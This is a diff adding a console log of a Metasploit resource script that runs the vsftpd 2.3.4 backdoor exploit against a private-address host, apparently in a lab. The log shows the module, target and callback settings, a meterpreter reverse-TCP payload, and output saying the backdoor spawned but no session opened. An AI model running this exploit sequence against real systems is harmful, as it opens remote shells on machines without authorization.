@@ -1,0 +1,32 @@
+[1m[34m[*][0m Processing scripts/msf_vsftpd.rc for ERB directives.
+resource (scripts/msf_vsftpd.rc)> use exploit/unix/ftp/vsftpd_234_backdoor
+[0m[1m[34m[*][0m Using configured payload cmd/linux/http/x86/meterpreter_reverse_tcp
+resource (scripts/msf_vsftpd.rc)> set RHOSTS 172.28.0.10
+[0mRHOSTS => 172.28.0.10
+resource (scripts/msf_vsftpd.rc)> set RPORT 21
+[0mRPORT => 21
+resource (scripts/msf_vsftpd.rc)> set LHOST 172.28.0.1
+[0mLHOST => 172.28.0.1
+resource (scripts/msf_vsftpd.rc)> set LPORT 4444
+[0mLPORT => 4444
+resource (scripts/msf_vsftpd.rc)> set ExitOnSession false
+[0m[1m[33m[!][0m Unknown datastore option: ExitOnSession.
+ExitOnSession => false
+resource (scripts/msf_vsftpd.rc)> exploit -z
+[0m[1m[34m[*][0m Started reverse TCP handler on 172.28.0.1:4444 
+[1m[34m[*][0m 172.28.0.10:21 - Running automatic check ("set AutoCheck false" to disable)
+/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/recog-3.1.29/lib/recog/fingerprint/regexp_factory.rb:34: warning: nested repeat operator '+' and '?' was replaced with '*' in regular expression
+[1m[34m[*][0m 172.28.0.10:21 - FTP banner hints its vulnerable: 220 (vsFTPd 2.3.4)
+[1m[32m[+][0m 172.28.0.10:21 - The target appears to be vulnerable. vsftpd 2.3.4 banner detected; backdoor may be present
+[1m[32m[+][0m 172.28.0.10:21 - Backdoor has been spawned!
+[1m[34m[*][0m Exploit completed, but no session was created.
+resource (scripts/msf_vsftpd.rc)> sleep 25
+[0mresource (scripts/msf_vsftpd.rc)> sessions -l
+[0m
+Active sessions
+===============
+
+No active sessions.
+
+resource (scripts/msf_vsftpd.rc)> exit
+[0m
